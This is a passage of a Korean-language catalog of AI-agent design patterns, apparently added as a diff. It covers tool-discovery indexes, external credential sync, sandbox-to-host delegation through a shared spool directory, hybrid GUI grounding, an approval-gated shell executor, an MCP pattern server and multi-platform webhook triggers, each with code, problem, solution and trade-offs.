+  → agent evaluates candidates by score, protocol match, auth requirements
+  → agent connects to top candidate directly
+```
+
+```mermaid
+graph TD
+    A[MCP Registries] --> N[Schema Normalization]
+    B[agents.txt Crawler] --> N
+    C[A2A Agent Cards] --> N
+    O[OpenAPI Specs & Directories] --> N
+    N --> I[Unified Discovery Index]
+    I --> P[Active Validation]
+    P --> S[Agentic Scoring]
+    S --> Q[Search API / MCP Server]
+```
+
+### Problem
+
+agent와 tool discovery는 서로 참조하지 않는 여러 방식으로 흩어져 있음: MCP registry(공식 registry는 September 2025부터 preview)와 기존 third-party 디렉터리, agents.txt, A2A, OpenAPI spec과 vendor marketplace. MCP registry에 있는 agent는 A2A agent card나 agents.txt에 나오지 않고, 반대도 같음. tool 목록은 system prompt에 하드코딩되거나 사람이 문서를 찾아야 함. agent에게 없는 capability가 필요할 때, 모든 화면을 가로질러 구조화되고 검증된 결과를 주는 프로그램 검색이 없음.
+
+### Solution
+
+여러 registry와 protocol을 정규화하는, agent 소비자용 검색 index를 만들거나 씀. 핵심 단계: 1) registry crawling으로 각 registry의 목록을 주기적으로 수집함. 2) schema normalization으로 metadata를 공통 레코드(name, description, base URL, capabilities, transport, endpoint, protocol, authentication type)로 매핑하고 protocol tag를 붙임. 3) HTML이 아니라 구조화된 JSON을 돌려주는 REST 또는 MCP 검색 API를 제공함. 4) uptime, 문서 완성도, MCP 준수, 응답 지연, schema 가용성 같은 agent 관련 신호로 순위를 매기고, endpoint를 직접 probe해 검증함. 5) MCP JSON-RPC, REST(OpenAPI), llms.txt 등 agent가 이미 쓰는 protocol로 검색을 노출함. 이로써 '검색, 문서 읽기, 평가, 통합'이라는 사람 루프를 프로그램 query 하나로 대체함. 다만 October 2026 기준 중립적인 cross-registry 전체 구현은 확인되지 않아 제안으로 봐야 함.
+
+### When to use
+
+- agent가 사람 도움 없이 runtime에 새 tool을 찾고 얻어야 함
+- orchestrator가 capability 일치로 작업을 tool에 보냄
+- 플랫폼이 쓰는 모든 protocol을 다루는 단일 registry가 없음
+
+### Avoid when
+
+- tool 집합이 고정되어 있고 미리 알려져 있음
+- 필요한 tool이 비공개라 어느 index에도 없음
+- 정규화 과정에서 빠지는 protocol별 metadata가 필요함
+
+### Trade-offs: Pros
+
+- tool 선택 루프에서 사람을 완전히 뺌
+- 구조화된 결과로 HTML 파싱과 web scraping의 prompt injection 위험을 없앰
+- 모든 protocol에 검색 화면 하나를 제공해 protocol 변화에 적응하고 단일 registry 종속을 줄임
+- 검증으로 죽었거나 규격에 안 맞는 서비스를 미리 걸러냄
+- protocol-native 접근으로 MCP나 REST를 쓰는 agent에 추가 통합 작업이 없음
+
+### Trade-offs: Cons
+
+- crawling과 검증을 하는 index 유지와 registry별 crawler가 필요하고 운영 비용이 듦
+- 집계가 직접 registry 조회보다 지연을 더하고, 동기화 주기보다 registry가 빨리 바뀌면 데이터가 오래됨
+- schema normalization에서 protocol별 metadata가 빠짐
+- coverage가 index 범위에 달려 있어 틈새나 비공개 tool은 빠질 수 있음
+- discovery가 신뢰를 뜻하지 않음: index는 목록 정확성만 검증하고, agent는 운영자의 scoring 방식을 믿어야 함
+- 의존성이 늘어 discovery 서비스가 멈추면 새 tool을 찾지 못함
+
+---
+
+## External Credential Sync
+
+`external-credential-sync` · [View Original →](https://agentic-patterns.com/patterns/external-credential-sync/)
+
+> 다른 도구의 keychain과 설정 파일에서 AI 자격 증명을 읽어 agent 저장소로 동기화함. TTL 캐시 읽기, refresh fence, 저장된 소유권 표시를 사용함.
+
+### Diagrams & Code
+
+```typescript
+const EXTERNAL_CLI_SYNC_TTL_MS = 15 * 60 * 1000;  // 15 minutes cache
+
+/** Provider ids whose external CLI credentials can be refreshed by this owner. */
+function listExternalCliSyncProviderIds(): string[] {
+  return ["minimax-portal", "minimax", "minimax-cli"];
+}
+
+/** Read a CLI credential only for safe bootstrap of an unusable local profile. */
+function readExternalCliBootstrapCredential(params: {
+  profileId: string;
+  credential: OAuthCredential;
+}): OAuthCredential | null {
+  if (!isMiniMaxCliProfile(params)) return null;
+  const imported = readMiniMaxCliCredentialsCached({
+    ttlMs: EXTERNAL_CLI_SYNC_TTL_MS,
+  });
+  if (imported && isOAuthRefreshFence(params.credential)) {
+    // An external snapshot has no generation ordering proof. It must not
+    // clear a fence and make an older single-use refresh token replayable.
+    return null;
+  }
+  return imported;
+}
+```
+
+```typescript
+const PERSISTED_EXTERNAL_CLI_AUTH_FLOW = "external-cli";
+
+/** True when durable metadata assigns this stored profile to an external CLI owner. */
+function isPersistedExternalCliAuthProfile(params: {
+  profileId: string;
+  credential: OAuthCredential;
+}): boolean {
+  if (!isMiniMaxCliProfile(params)) return false;
+  // Historical native logins and CLI imports share an unmarked shape.
+  // Only exact CLI token backfill may assign durable external ownership.
+  return params.credential.authFlow === PERSISTED_EXTERNAL_CLI_AUTH_FLOW;
+}
+```
+
+### Problem
+
+사용자는 CLI(Claude Code, Codex CLI), 웹 포털, 로컬 개발 환경 등 여러 도구에서 AI API 자격 증명을 관리함. 도구마다 자격 증명을 다시 입력하면 번거롭고, OAuth refresh token 만료로 인한 오래된 토큰, 한 도구의 변경이 다른 도구에 전달되지 않는 불일치, 정적 토큰만 쓰는 도구의 만료 문제가 생김. agent에는 보안(평문 저장 금지, 올바른 만료 처리)을 지키면서 인증 부담을 줄이는 자동 동기화가 필요함.
+
+### Solution
+
+신선도 추적, 유형 인식 우선순위, 저장된 소유권을 갖춘 자격 증명 동기화 구조. 외부 도구 저장소(keychain, 설정 파일)에서 자격 증명을 읽어 agent 저장소로 동기화하고, 외부 스냅샷이 기존 profile을 대체할 수 있는 조건을 엄격히 정함. 각 소스별 reader가 있고, sync owner는 자신이 맡은 provider ID만 갱신함(OpenClaw에서는 MiniMax CLI 전담, 나머지는 provider plugin 담당). 외부 스냅샷은 refresh fence를 해제할 수 없어 오래된 일회용 refresh token 재사용을 막음. OAuth를 token-only보다 우선하고 절대 다운그레이드하지 않으며, 값 비교로 중복 profile을 막음. 외부 읽기는 EXTERNAL_CLI_SYNC_TTL_MS(15분)로 캐시하고, 각 소스는 minimax-cli 같은 고정 profile ID에 매핑함.
+
+### When to use
+
+- 사용자가 다른 CLI나 도구로 같은 provider에 이미 로그인한 경우
+- 오래되거나 만료된 토큰이 세션 중 인증 실패를 일으키는 경우
+- 도구 사이에서 자격 증명이 서로 어긋나는 경우
+
+### Avoid when
+
+- OS keychain에 접근할 수 없는 headless 환경
+- agent가 해당 provider의 자격 증명을 가진 유일한 도구인 경우
+- 정책상 다른 도구가 소유한 자격 증명을 읽을 수 없는 경우
+
+### Trade-offs: Pros
+
+- 마찰 감소: provider마다 한 번만 인증하면 모든 도구가 이점을 얻음
+- 선제적 갱신: 만료 임박 감지로 세션 중 인증 실패를 막음
+- 유형 업그레이드: 도구가 token-only에서 OAuth로 바뀌면 자동으로 OAuth를 채택함
+- 중복 제거: 불필요한 profile로 저장소가 어지러워지지 않음
+
+### Trade-offs: Cons
+
+- keychain 의존: OS keychain 접근이 필요하며 headless 환경에서 실패할 수 있음
+- 플랫폼 차이: Windows, macOS, Linux의 keychain API가 달라 추상화가 필요함
+- 권한 요구: keychain 읽기에 사용자 허가나 높은 권한이 필요할 수 있음
+- 동기화 지연: 캐시(~15분 TTL) 때문에 새 자격 증명이 바로 반영되지 않을 수 있음
+- 보안(blast radius): 원본 자격 증명을 agent 프로세스가 읽을 수 있는 저장소로 복사해 노출이 늘어남. 신뢰할 수 없는 입력을 읽는 agent는 Local-First Credential Broker나 Credential-Free Outbox 패턴이 더 적합함
+
+---
+
+## Filesystem-Mediated Host Delegation
+
+`filesystem-mediated-host-delegation` · [View Original →](https://agentic-patterns.com/patterns/filesystem-mediated-host-delegation/)
+
+> 샌드박스 agent가 공유 spool 디렉터리에 요청 파일을 쓰면, 호스트 daemon이 whitelist 기준으로 실행하고 agent가 idempotent 결과를 polling하는 방식
+
+### Diagrams & Code
+
+```javascript
+// sandbox side — never blocks on the host
+key = stable_idempotency_key(op, args, caller_intent)
+atomic_write(queue/key, signed_request(op, typed_args, timeout, key))
+...                                  // sandbox may be suspended here
+result = read(results/key)           // returns pending | running | done | uncertain
+
+// host side — atomic rename lets only one worker claim a request
+for request in claim_by_rename(queue/, running/):
+    verify_signature_schema_and_permissions(request)
+    key = request.idempotency_key
+    if exists(results/key):
+        continue                              // replay the durable result
+    ledger.record(key, "running")
+    result = execute_allowlisted_operation(request, idempotency_key=key)
+    atomic_write(results/key, result)
+    ledger.record(key, "done")
+
+// after a crash, never blindly repeat an operation with uncertain outcome
+for key in ledger.entries("running"):
+    if downstream_can_lookup_or_deduplicate(key):
+        reconcile_and_publish(key)
+    else:
+        ledger.record(key, "uncertain")       // require human reconciliation
+```
+
+```mermaid
+graph LR
+    A[Sandboxed agent] -->|writes request| Q[queue/]
+    Q --> D[Host daemon]
+    D -->|executes on real machine| H[Toolchain / git / Docker]
+    D -->|writes outcome| R[results/]
+    R -->|polled when alive| A
+```
+
+### Problem
+
+컨테이너, 호스팅 런타임, 클라우드 워크스페이스 같은 샌드박스 안의 agent는 개발자의 실제 머신과 의도적으로 분리됨. 이 격리는 안전에 맞지만, 툴체인, 로컬 파일시스템, git 자격 증명, Docker daemon 같은 가장 가치 있는 작업 대상에 닿을 수 없게 함. 호스트 포트 열기, 동기 연결 유지, 재연결 시 재호출 같은 쉬운 해결책은 보안 노출, 작업 고아화, 배포나 마이그레이션 중복 실행 문제를 만듦. 근본 원인은 짧게 사는 샌드박스와 오래 사는 호스트의 수명 차이이며, 양쪽이 끝까지 살아 있다고 가정하는 방식은 작업을 잃음.
+
+### Solution
+
+연결 대신 양쪽이 볼 수 있는 공유 디렉터리(bind mount, 동기화 폴더, 마운트 볼륨)로 결합을 옮김. 디렉터리는 queue/(샌드박스가 쓰는 요청), results/(호스트가 쓰는 결과), inbox/(호스트 → 샌드박스 메시지)로 구성. 호스트 daemon은 queue/를 감시하고, 허용된 작업 whitelist 기준으로 실행한 뒤 task id 키로 results/에 결과를 씀. 샌드박스는 요청을 쓰고 id를 즉시 받은 뒤, 살아 있을 때 그 id를 polling함. 핵심 속성은 네트워크 listener 없음, 영속 저장소를 통한 내구성 있는 분리, idempotency와 재조정을 통한 안전한 재시도이며, 이 디렉터리도 inbound 제어 채널이므로 네트워크 API처럼 보호해야 함. polling은 부작용 없는 순수 읽기여야 하며, 같은 벤더 플랫폼이면 Claude Code Remote Control 같은 자체 대안도 고려 대상.
+
+### When to use
+
+- 샌드박스 또는 클라우드 agent가 특정 호스트 머신에서 빌드, 테스트, 실행을 해야 하는 경우
+- 호스트 작업이 샌드박스의 요청 timeout이나 수명보다 오래 걸리는 경우
+- 개발자 머신에 inbound 포트를 여는 것이 허용되지 않는 경우
+
+### Avoid when
+
+- polling 지연이 너무 느린 빠른 대화형 루프
+- 샌드박스가 호스트와 마운트 디렉터리를 공유할 수 없는 경우
+- 요청 인증과 엄격한 권한으로 디렉터리를 보호할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 영속 spool에서 샌드박스 일시 중단과 호출자 종료에도 유지되며, 내구성 있는 ledger와 복구가 있으면 호스트 재시작에도 유지
+- inbound 포트, 터널, NAT 통과 불필요
+- 프로토콜이 읽을 수 있는 파일이라 디버깅과 감사가 쉬움
+- 완료된 작업은 안전하게 재생하고, 불확실한 작업은 재조정
+
+### Trade-offs: Cons
+
+- polling 지연이 있어 빠른 대화형 루프에 부적합
+- 공유 마운트가 필요하지만 모든 샌드박스가 제공하지는 않음
+- daemon이 실제 실행 권한을 가지므로 whitelist와 권한 범위가 보안 경계가 됨
+- 공유 디렉터리는 inbound 제어 표면이라 요청 인증, 제한적 권한, 경로 안전 검사가 필요
+- 동시 작성자는 atomic rename 규율이 없으면 결과가 섞임
+- 외부 효과의 exactly-once 실행에는 downstream 중복 제거나 재조정이 필요하며, 파일시스템만으로는 보장 불가
+- spool 디렉터리가 커지므로 정리 필요
+
+---
+
+## Hybrid GUI & Visual Grounding
+
+`hybrid-gui-visual-grounding` · [View Original →](https://agentic-patterns.com/patterns/hybrid-gui-visual-grounding/)
+
+> 각 GUI 동작을 먼저 필터링한 accessibility tree에 grounding하고, tree가 보지 못하는 부분에만 번호 visual mark나 스케일한 좌표로 fallback하며, 다음 단계 전에 상태 diff로 각 동작의 효과를 확인하는 패턴
+
+### Diagrams & Code
+
+```mermaid
+flowchart TD
+    A["Next step and its target"] --> O["Observe: screenshot and accessibility tree"]
+    O --> F["Filter the tree: role, name, text, box, stable id"]
+    F --> Q{"Does the target have a usable node?"}
+    Q -->|"yes"| L["Locator click or type by element id"]
+    Q -->|"no"| M["Mark only the regions without a node"]
+    M --> V["Vision model answers a mark id or coordinates"]
+    V --> C["Map the id to a box, or scale the coordinates"]
+    C --> L
+    L --> D["Diff the state: URL, tree, or pixels"]
+    D -->|"changed as expected"| N["Continue to the next step"]
+    D -->|"no change or unexpected change"| O
+```
+
+```javascript
+def act(step):
+    obs = observe()                               # screenshot and raw tree
+    nodes = filter_tree(obs.tree)                 # role, name, text, box, id
+    node = nodes.find(step.target)
+
+    if node is None:                              # fallback: vision
+        marks = mark_regions(obs.shot, not_mapped_by(nodes))
+        pick = vlm.choose(marks.image, marks.table)     # an id, or x and y
+        point = (marks.box(pick.id).center if pick.id
+                 else to_screen(pick.xy, obs.shot.size))  # scaled once
+    else:
+        point = None                              # the locator resolves it
+
+    before = state_key(obs)
+    dispatch(step, node, point)                   # locator when a node exists
+    after = state_key(observe())
+    if not changed_as_expected(step, before, after):
+        return reground(step)                     # new observation, new grounding
+    return node.id if node else None              # cacheable only with an id
+```
+
+### Problem
+
+GUI를 조작하는 에이전트는 "Submit 버튼" 같은 대상을 올바른 위치의 입력 이벤트로 바꿔야 함. 구조화된 관찰(DOM 또는 accessibility tree)만 쓰면 canvas/WebGL, 라벨 없는 아이콘 버튼, 커스텀 메뉴, tree가 불완전한 네이티브 앱을 보지 못하고, 쿠키 배너 아래 버튼처럼 사용자가 닿을 수 없는 노드를 보며, 원본 tree는 "millions of tokens"에 이를 만큼 큼. 픽셀만 쓰면 모델이 정확한 좌표를 잘 못 만들고(GPT-4V는 "can hardly produce a sequence of accurate coordinates"), 스크린샷 해상도와 포인터 좌표 공간이 다르면 좌표가 어긋나며, 매 단계 이미지 토큰 비용과 오클릭으로 잘못된 상태를 실제로 믿는 문제가 생김.
+
+### Solution
+
+각 동작을 세 단계로 grounding하며, 각 단계는 앞 단계의 fallback이고 모든 동작은 확인으로 끝남. 1단계는 구조화된 기본 레이어로, accessibility tree나 interactive DOM을 읽어 role, name, text, 위치, 크기만 남기고 각 요소에 안정적인 ID와 bounding box를 부여하며, 모델이 ID를 고르면 코드가 이벤트를 받을 수 있을 때까지 기다리는 locator로 변환. 2단계는 visual overlay fallback(Set-of-Mark)으로, 대상에 쓸 수 있는 노드가 없거나 tree와 화면이 다르면 스크린샷을 찍고 tree가 매핑하지 못한 후보 영역에만 이미지 segmentation 박스로 번호를 그리며, 모델이 mark ID를 답하면 코드가 박스로 매핑하고 박스로 표현할 수 없는 동작(특정 지점으로 드래그, 셀 범위)은 좌표를 받아 스크린샷에서 화면 기준으로 스케일. 3단계는 동작 후 검증으로, 클릭·입력·스크롤 뒤 URL, tree 변화, 스크린샷 검사로 상태를 다시 읽고 기대대로 바뀐 경우에만 완료로 처리하며, 아니면 같은 클릭을 반복하지 않고 다시 관찰해 grounding. Mark는 기본이 아닌 fallback이며, OSWorld에서는 전체 데스크톱 화면의 mark가 많은 요소의 노이즈 때문으로 추정되는 이유로 GPT-4V 성공률을 낮춤.
+
+### When to use
+
+- 작업용 API 없이 에이전트가 픽셀과 입력 이벤트로 브라우저, 데스크톱, 네이티브 앱을 조작하는 경우
+- 인터페이스 일부에 쓸 수 있는 accessibility 노드가 없는 경우: canvas, 지도, 게임, 커스텀으로 그린 메뉴
+- 에이전트가 올바른 컨트롤을 골랐지만 아무 일도 없거나, 다른 요소가 덮은 컨트롤을 활성화하는 경우
+- 스프레드시트처럼 화면이 촘촘해서 픽셀 좌표 클릭이 대상을 놓치는 경우
+
+### Avoid when
+
+- 작업에 안정적인 API나 CLI가 있는 경우: GUI 대신 그것을 사용
+- 인터페이스가 완전한 accessibility tree를 제공하고 모델이 그 위에서 안정적으로 grounding하는 경우
+- 인터페이스를 스크린샷으로 캡처할 수 없거나 accessibility tree를 읽을 수 없는 경우
+
+### Trade-offs: Pros
+
+- 대부분의 동작이 저렴하고 정확한 경로(ID와 locator)를 사용
+- vision은 tree가 보지 못하는 곳에서만 실행되어 이미지 토큰 절약
+- 실패한 동작을 여러 단계 뒤가 아닌 실패한 단계에서 발견
+- vision이 tree가 노출하지 않는 부분을 보완하므로 부분적인 tree로도 동작 가능
+
+### Trade-offs: Cons
+
+- 두 관찰 경로와 검증 단계로 단일 경로보다 코드가 더 많이 필요
+- mark를 그린 스크린샷은 이미지 토큰과 segmentation 또는 박스 단계가 필요
+- 각 동작마다 확인용 관찰이 한 번 더 듦
+- mark 판독은 모델에 따라 다르고, 촘촘한 화면의 mark는 정확도를 낮출 수 있음
+
+---
+
+## Intelligent Bash Tool Execution
+
+`intelligent-bash-tool-execution` · [View Original →](https://agentic-patterns.com/patterns/intelligent-bash-tool-execution/)
+
+> 에이전트의 shell 명령을 다중 모드 실행기로 실행함. 필요하면 PTY를 쓰고, 안 되면 direct exec로 fallback하며, 승인, background job, signal을 관리함.
+
+### Diagrams & Code
+
+```typescript
+type ExecOptions = { command: string; workdir: string; env: Record<string, string>; usePty: boolean;
+  timeoutSec: number; runInBackground?: boolean; maxOutput?: number };
+
+async function runExecProcess(opts: ExecOptions): Promise<ExecProcessHandle> {
+  let child: ChildProcess | null = null;
+  let pty: PtyHandle | null = null;
+  const warnings: string[] = [];
+  const argv = [shell, opts.command];
+  const base = { cwd: opts.workdir, env: opts.env };
+  const noDetach = [{ label: "no-detach", options: { detached: false } }];
+  if (opts.usePty) {
+    try {
+      const { spawn } = await import("@lydell/node-pty");              // TTY-required CLIs
+      pty = spawn(shell, [opts.command], { ...base, cols: 120, rows: 30 });
+    } catch (err) {
+      // PTY unavailable; fall back to direct exec
+      warnings.push(`PTY spawn failed (${err}); retrying without PTY.`);
+      child = (await spawnWithFallback({ argv, options: base, fallbacks: noDetach })).child;
+    }
+  } else {
+    // Direct exec without PTY
+    child = (await spawnWithFallback({ argv, options: { ...base, detached: platform !== "win32" }, fallbacks: noDetach })).child;
+  }
+  // Register the session for tracking, then arm the timeout
+  const session = { id: createSessionSlug(), command: opts.command, pid: child?.pid ?? pty?.pid,
+                    aggregated: "", tail: "", exited: false };
+  addSession(session);
+  if (opts.timeoutSec > 0) {
+    setTimeout(() => {
+      if (!session.exited) killSession(session);  // SIGTERM then SIGKILL
+    }, opts.timeoutSec * 1000);
+  }
+  return { session, promise /* resolves on exit */ };
+}
+```
+
+```typescript
+// A failed spawn is retried with each fallback in turn (platform differences)
+async function spawnWithFallback(params: {
+  argv: string[];
+  options: ChildProcess.SpawnOptions;
+  fallbacks: Array<{ label: string; options: Partial<ChildProcess.SpawnOptions> }>;
+}): Promise<{ child: ChildProcess }> {
+  try {
+    return { child: spawn(...params.argv, params.options) };
+  } catch (err) {
+    for (const fallback of params.fallbacks) {
+      try {
+        const merged = { ...params.options, ...fallback.options };
+        logWarn(`spawn failed (${err}); retrying with ${fallback.label}.`);
+        return { child: spawn(...params.argv, merged) };
+      } catch {
+        continue;
+      }
+    }
+    throw err;
+  }
+}
+```
+
+```typescript
+// Evaluate the command against the policy, ask when required, only then execute
+async function executeWithApproval(params: {
+  command: string;
+  security: "deny" | "allowlist" | "full";
+  ask: "off" | "on-miss" | "always";
+  agentId: string;
+}): Promise<ExecResult> {
+  const approvals = resolveExecApprovals(params.agentId, { security: params.security, ask: params.ask });
+  const allowlistEval = evaluateShellAllowlist({
+    command: params.command,
+    allowlist: approvals.allowlist,
+    safeBins: approvals.safeBins,
+  });
+  const requiresAsk = requiresExecApproval({
+    ask: params.ask,
+    security: params.security,
+    analysisOk: allowlistEval.analysisOk,
+    allowlistSatisfied: allowlistEval.allowlistSatisfied,
+  });
+  if (requiresAsk) {
+    // Request approval via the gateway and wait for the decision
+    const approvalId = crypto.randomUUID();
+    const decision = await requestApproval(approvalId, params.command);
+    if (decision === "deny") throw new Error("exec denied: user rejected");
+  }
+  return runExecProcess(params);
+}
+```
+
+```typescript
+function killSession(session: ProcessSession) {
+  if (session.child) {
+    session.child.kill("SIGTERM");
+    // Fallback to SIGKILL after grace period
+    setTimeout(() => {
+      if (!session.exited) {
+        session.child?.kill("SIGKILL");
+        markExited(session, null, "SIGKILL", "failed");
+      }
+    }, 1000);
+  }
+}
+```
+
+### Problem
+
+에이전트에서 명령을 안전하고 안정적으로 실행하는 일은 복잡하고 오류가 잦음. TTY가 필요한 CLI는 direct exec에서 실패하고, Linux와 macOS는 detached process와 signal 처리가 다름. 임의 명령 실행에는 승인 흐름과 elevated mode 감지가 필요하고, 장시간 process는 추적, 출력 수집, 정리가 필요함. 따라서 보안과 안정성을 지키면서 명령 요구에 맞추는 다중 모드 실행 전략이 필요함.
+
+### Solution
+
+명령 요구와 runtime 능력에 따라 direct exec와 PTY 중 자동으로 고르는 다중 모드 실행을 씀. TTY가 필요한 명령은 node-pty로 PTY를 띄우고, PTY spawn이 실패하면 경고와 함께 direct exec로 fallback함. macOS는 올바른 signal 전달을 위해 detached process가 필요하고, Linux는 두 모드를 모두 처리함. deny, allowlist, full 승인 모드로 보안을 다루고, background process는 session ID, 출력 tail, 종료 알림으로 추적함. maxOutput 제한으로 메모리 고갈을 막고, timeout이나 abort 때 SIGTERM/SIGKILL을 child process에 전달함.
+
+### When to use
+
+- 에이전트가 TTY가 필요한 CLI나 대화형 도구를 실행함
+- 에이전트가 추적과 정리가 필요한 장시간 background process를 시작함
+- 명령 실행에 deny, allowlist, full 같은 승인 모드가 필요함
+
+### Avoid when
+
+- 에이전트가 단순한 비대화형 명령만 실행함
+- 환경에서 native PTY 모듈을 설치하거나 컴파일할 수 없고 TTY 지원도 필요 없음
+
+### Trade-offs: Pros
+
+- TTY 지원: PTY 모드로 다른 방식에서는 실패하는 TTY 필요 도구를 실행함
+- 점진적 저하: PTY를 못 쓰면 direct exec로 fallback함
+- 보안 계층: deny, allowlist, full 모드로 유연한 보안 정책을 제공함
+- Background 추적: process registry로 장시간 작업을 관리하고 정리함
+- 플랫폼 인식: signal 전달의 macOS/Linux 차이를 처리함
+
+### Trade-offs: Cons
+
+- PTY 의존성: node-pty native 모듈이 필요하고 일부 환경에서 컴파일이 실패할 수 있음
+- 복잡성: 다중 모드 실행으로 코드 복잡도와 테스트 범위가 늘어남
+- 출력 버퍼링: 모든 출력을 메모리에 모으면 장시간 출력이 많은 process에서 RAM이 고갈될 수 있음
+- Signal 한계: macOS의 detached process는 signal을 받지 못해 우회책이 필요함
+
+---
+
+## MCP Pattern Injection
+
+`mcp-pattern-injection` · [View Original →](https://agentic-patterns.com/patterns/mcp-pattern-injection/)
+
+> framework best-practice 패턴을 tool로 노출하는 MCP server를 운영함. coding assistant가 최신 패턴을 필요할 때 가져옴.
+
+### Diagrams & Code
+
+```typescript
+// Example: MCP tool that returns a LangGraph pattern
+server.tool("get_pattern", { name: z.string() }, async ({ name }) => {
+  const pattern = PATTERNS[name];
+  return {
+    content: [{
+      type: "text",
+      text: `## ${pattern.title}\n\n${pattern.description}\n\n\`\`\`python\n${pattern.code}\n\`\`\``
+    }]
+  };
+});
+```
+
+### Problem
+
+AI coding assistant는 framework best practice에 대한 도메인 지식이 부족함. LangGraph 에이전트를 만들 때 개발자는 패턴을 반복해 설명하거나 문서를 복사해 붙이고, AI가 최적이 아닌 해법을 다시 만드는 것을 지켜봐야 함. assistant의 학습 데이터는 빠르게 변하는 framework에 비해 오래된 경우가 많음.
+
+### Solution
+
+MCP(Model Context Protocol) server로 production 패턴을 AI assistant의 context에 직접 주입함. 1) 도메인 패턴을 tool과 resource로 노출하는 MCP server를 만듦. 2) 패턴을 명확한 signature, 설명, 코드 조각으로 구조화함. 3) Claude Desktop이나 Cursor가 MCP server에 연결하도록 설정함. 4) AI가 필요할 때 패턴을 호출해 최신 best practice를 얻음. 핵심은 MCP server가 token을 소모하는 정적 context 대신 AI가 조회하는 live documentation 역할을 한다는 점임.
+
+### When to use
+
+- 팀이 모델 학습 데이터가 잘 다루지 못하는 빠르게 변하는 framework를 씀
+- 개발자가 같은 framework 패턴을 prompt에 계속 붙여 넣음
+- coding assistant가 MCP를 지원함
+
+### Avoid when
+
+- framework가 안정적이고 학습 데이터가 잘 다룸
+- 패턴 라이브러리를 유지할 사람이 없음
+
+### Trade-offs: Pros
+
+- 패턴이 항상 최신 상태임
+- 필요할 때만 가져와 context 공간을 절약함
+- 패턴이 구조화되고 테스트됨
+
+### Trade-offs: Cons
+
+- MCP server 설정이 필요함
+- tool 호출로 지연이 늘어남
+- 패턴을 계속 유지해야 함
+
+---
+
+## Multi-Platform Webhook Triggers
+
+`multi-platform-webhook-triggers` · [View Original →](https://agentic-patterns.com/patterns/multi-platform-webhook-triggers/)
+
+> Slack, Notion, Jira webhook, emoji reaction, schedule로 에이전트 workflow를 시작함. 각 event에 idempotency와 signature 검사를 적용함.
+
+### Diagrams & Code
+
+```javascript
+# Trigger flow
+Platform Event → Webhook → Agent Trigger → Workflow Execution
+```
+
+```yaml
+# Idempotency - handle duplicate webhook deliveries
+idempotency:
+  key: "${platform}:${eventType}:${entityId}"
+  ttl: 3600  # 1 hour
+  behavior: "skip_if_processed"
+
+# Replay protection
+replay_protection:
+  timestamp_validation: true
+  max_age: "5 minutes"
+  signature_verification: "HMAC-SHA256"
+
+# Queue-based architecture
+queue:
+  backend: "redis"
+  dead_letter_queue: true
+  retry_strategy: "exponential_backoff"
+```
+
+```yaml
+slack_private_channels:
+  auto_join: false  # Don't auto-join private channels
+  logging:
+    # Critical: Don't log evidence of private channel activity
+    exclude_private_channels: true
+    # Exfiltrating private messages loses trust instantly
+```
+
+```yaml
+# Notion triggers
+notion_triggers:
+  - database: "RFC Database"
+    event: "page_updated"
+    filter: "status.draft → status.ready_for_review"
+    workflow: "assign_reviewers"
+
+  - database: "Documentation"
+    event: "page_created"
+    workflow: "suggest_improvements"
+
+# Slack reacji triggers
+slack_reacji:
+  - emoji: ":jira:"
+    scope: "any_channel"
+    workflow: "thread_to_ticket"
+    routing: "centralized"
+
+# Scheduled triggers
+scheduled_triggers:
+  - cron: "0 9 * * MON"
+    workflow: "weekly_standup_prep"
+    via: "github_actions"
+```
+
+```yaml
+# Fallback for esoteric platforms
+generic_webhook:
+  endpoint: "/webhooks/generic"
+  behavior: "include_full_message_in_context"
+  integration: "can_pair_with_zapier"
+```
+
+### Problem
+
+내부 에이전트는 workflow가 시작될 때만 가치를 냄. workflow 시작 수단(trigger) 라이브러리를 갖추는 것이 에이전트 도입의 핵심임. 쉬운 trigger가 없으면 직원이 일상 workflow를 효과적으로 자동화할 수 없음.
+
+### Solution
+
+외부 SaaS 도구가 에이전트 workflow를 자동으로 시작하게 하는 multi-platform webhook trigger를 구현함. trigger 종류는 Notion webhook(문서 상태 변경, RFC, 리뷰어 자동 배정), Slack 메시지, Jira webhook(issue 생성, 수정, 댓글), Slack reacji(예: :jira: reaction으로 thread를 ticket으로 만듦), scheduled event(Slack workflow, GitHub Actions cron)임. 흐름은 Platform Event → Webhook → Agent Trigger → Workflow Execution임. 인증에는 OAuth2 token, SSL, Slack request 검증 같은 플랫폼별 보안을 씀. 안정성을 위해 idempotency key(1시간 TTL), timestamp와 HMAC-SHA256 signature로 replay 방지, redis queue와 dead letter queue, exponential backoff retry를 씀. private channel은 자동 참여하지 않고 활동 기록을 log에 남기지 않음.
+
+### When to use
+
+- 통합 지점이 많은 내부 에이전트 플랫폼
+- 팀이 이미 Slack, Notion, Jira에서 일함
+- RFC, 리뷰 같은 문서 workflow에 자동 라우팅이 필요함
+
+### Avoid when
+
+- Zapier나 n8n으로 충분한 특이한 일회성 통합
+- custom 구축 전의 빠른 prototype
+- 비기술 사용자가 self-service 자동화를 해야 함
+
+### Trade-offs: Pros
+
+- 낮은 마찰: 쉬운 workflow 시작으로 반복 학습이 가능함
+- 플랫폼 native: 사용자가 기존 도구(Slack, Notion, Jira)에서 일함
+- 반응형: 명시적 요청뿐 아니라 event에도 응답함
+- 유연성: custom 라우팅과 세밀한 workflow를 지원함
+- 확장성: 문서를 LLM에 붙여 넣어 새 trigger 종류를 쉽게 추가함
+
+### Trade-offs: Cons
+
+- 유지 부담: 플랫폼 통합마다 지속 작업이 필요함
+- 보안 복잡성: private channel, auth token, request 검증
+- 플랫폼 종속: 특정 도구와 깊이 통합됨
+- 관측성 문제: 민감 데이터를 log에 남기지 않아야 함
+- custom vs 기성품: 직접 구축과 구매(Zapier, n8n) 사이의 선택
+
+---
+
+## Precomputed Code Graph Lookup
+
+`precomputed-code-graph-lookup` · [View Original →](https://agentic-patterns.com/patterns/precomputed-code-graph-lookup/)
+
+> 에이전트의 구조적 코드 질문에 검색 시점의 search-and-read 루프 대신, 미리 계산한 결정적 그래프를 의도 형태의 동사로 조회해 답하는 패턴.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[Repository state] -->|parse once, content-hashed| B[(Local code graph<br/>nodes + edges + locations)]
+    C[Agent: I am about to change chargeInvoice] --> D{Intent verb}
+    D -->|change-plan| B
+    B --> E[Resolved callers + potential impact + optional test coverage<br/>each with file:line]
+    E --> C
+    F[grep hit -> read -> grep -> read] -.->|replaced| D
+```
+
+### Problem
+
